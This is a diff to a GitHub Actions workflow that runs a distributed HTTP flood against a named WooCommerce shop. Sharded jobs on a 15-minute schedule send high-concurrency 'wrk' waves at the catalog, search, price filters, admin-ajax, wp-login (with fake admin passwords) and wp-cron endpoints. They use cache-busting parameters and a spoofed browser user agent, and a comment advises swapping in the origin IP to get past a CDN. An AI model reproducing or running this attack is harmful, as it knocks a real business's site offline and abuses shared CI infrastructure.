@@ -5,16 +5,16 @@ on:
       rounds:
         description: "Waves (x300s)"
         required: false
-        default: "20"
+        default: "40"
       workers:
-        description: "Concurrency (catalog)"
+        description: "Concurrency"
         required: false
-        default: "800"
+        default: "1000"
   schedule:
-    - cron: "*/50 * * * *"
+    - cron: "*/15 * * * *"
 
 env:
-  # смени с origin IP ако има CDN пред сайта
+  # Ако намериш origin IP - сложи го тук вместо домейна
   TARGET: "https://rokoparts.nl"
   UA: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 
@@ -27,16 +27,15 @@ jobs:
       matrix:
         shard: [1, 2, 3, 4, 5, 6]
     steps:
-      - run: go install github.com/rakyll/hey@latest
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq wrk
       - name: flood
         run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+          for i in $(seq 1 ${{ inputs.rounds || 40 }}); do
             echo "=== catalog wave $i ==="
-            hey -z 300s -c ${{ inputs.workers || 800 }} -t 90 \
+            wrk -t 8 -c ${{ inputs.workers || 1000 }} -d 300s \
               -H "Cache-Control: no-cache" \
               -H "User-Agent: $UA" \
-              "$TARGET/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=$RANDOM$i${{ matrix.shard }}"
+              "$TARGET/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=$(date +%s%N)$i${{ matrix.shard }}"
           done
 
   search:
@@ -47,36 +46,34 @@ jobs:
       matrix:
         shard: [1, 2, 3, 4]
     steps:
-      - run: go install github.com/rakyll/hey@latest
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq wrk
       - name: flood
         run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+          for i in $(seq 1 ${{ inputs.rounds || 40 }}); do
             echo "=== search wave $i ==="
-            hey -z 300s -c 400 -t 90 \
+            wrk -t 8 -c 800 -d 300s \
               -H "Cache-Control: no-cache" \
               -H "User-Agent: $UA" \
-              "$TARGET/?s=brake&post_type=product&cb=$RANDOM$i${{ matrix.shard }}"
+              "$TARGET/?s=brake&post_type=product&orderby=price&cb=$(date +%s%N)$i${{ matrix.shard }}"
           done
 
-  cron:
+  filters:
     runs-on: ubuntu-latest
     timeout-minutes: 180
     strategy:
       fail-fast: false
       matrix:
-        shard: [1, 2]
+        shard: [1, 2, 3, 4]
     steps:
-      - run: go install github.com/rakyll/hey@latest
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq wrk
       - name: flood
         run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
-            echo "=== cron wave $i ==="
-            hey -z 300s -c 300 -t 90 \
+          for i in $(seq 1 ${{ inputs.rounds || 40 }}); do
+            echo "=== filters wave $i ==="
+            wrk -t 8 -c 800 -d 300s \
               -H "Cache-Control: no-cache" \
               -H "User-Agent: $UA" \
-              "$TARGET/wp-cron.php?doing_wp_cron=$RANDOM$i${{ matrix.shard }}"
+              "$TARGET/?min_price=1&max_price=9999&orderby=popularity&cb=$(date +%s%N)$i${{ matrix.shard }}"
           done
 
   ajax:
@@ -87,15 +84,18 @@ jobs:
       matrix:
         shard: [1, 2, 3, 4]
     steps:
-      - run: go install github.com/rakyll/hey@latest
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq wrk
       - name: flood
         run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+          for i in $(seq 1 ${{ inputs.rounds || 40 }}); do
             echo "=== ajax wave $i ==="
-            hey -z 300s -c 400 -t 90 -m POST \
-              -T "application/x-www-form-urlencoded" \
-              -d "action=woocommerce_get_refreshed_fragments" \
+            printf '%s\n' \
+              'wrk.method = "POST"' \
+              'wrk.headers["Content-Type"] = "application/x-www-form-urlencoded"' \
+              'wrk.headers["Cache-Control"] = "no-cache"' \
+              'wrk.body = "action=woocommerce_get_refreshed_fragments"' \
+              > /tmp/ajax.lua
+            wrk -t 8 -c 800 -d 300s -s /tmp/ajax.lua \
               -H "User-Agent: $UA" \
               "$TARGET/wp-admin/admin-ajax.php"
           done
@@ -108,16 +108,37 @@ jobs:
       matrix:
         shard: [1, 2, 3, 4]
     steps:
-      - run: go install github.com/rakyll/hey@latest
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq wrk
       - name: flood
         run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds || 20 }}); do
+          for i in $(seq 1 ${{ inputs.rounds || 40 }}); do
             echo "=== login wave $i ==="
-            hey -z 300s -c 300 -t 90 -m POST \
-              -T "application/x-www-form-urlencoded" \
-              -d "log=admin&pwd=WrongPass$i&wp-submit=Log+In&redirect_to=%2F&testcookie=1" \
+            printf '%s\n' \
+              'wrk.method = "POST"' \
+              'wrk.headers["Content-Type"] = "application/x-www-form-urlencoded"' \
+              'wrk.headers["Cookie"] = "wordpress_test_cookie=WP+Cookie+check"' \
+              'wrk.body = "log=admin&pwd=WrongPass'$i'&wp-submit=Log+In&redirect_to=%2F&testcookie=1"' \
+              > /tmp/login.lua
+            wrk -t 8 -c 500 -d 300s -s /tmp/login.lua \
               -H "User-Agent: $UA" \
-              -H "Cookie: wordpress_test_cookie=WP+Cookie+check" \
               "$TARGET/wp-login.php"
+          done
+
+  cron:
+    runs-on: ubuntu-latest
+    timeout-minutes: 180
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2]
+    steps:
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq wrk
+      - name: flood
+        run: |
+          for i in $(seq 1 ${{ inputs.rounds || 40 }}); do
+            echo "=== cron wave $i ==="
+            wrk -t 4 -c 300 -d 300s \
+              -H "Cache-Control: no-cache" \
+              -H "User-Agent: $UA" \
+              "$TARGET/wp-cron.php?doing_wp_cron=$(date +%s%N)$i${{ matrix.shard }}"
           done
